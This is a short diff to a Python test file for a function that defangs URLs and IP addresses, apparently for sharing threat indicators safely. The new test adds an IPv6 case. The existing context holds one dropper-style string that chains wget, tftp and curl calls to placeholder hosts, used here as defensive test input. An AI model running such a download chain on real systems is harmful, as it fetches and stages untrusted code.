@@ -28,3 +28,7 @@ def test_nothing_live_is_left():
     text = "cd /tmp; wget http://198.51.100.20/x; tftp 203.0.113.9; curl https://a.example/b"
     out = defang(text)
     assert not URL.search(out) and not IPV4.search(out)
+
+
+def test_ipv6_at_the_end_of_a_sentence_is_defanged():
+    assert defang("seen from 2001:db8::42.") == "seen from 2001[:]db8[:][:]42."
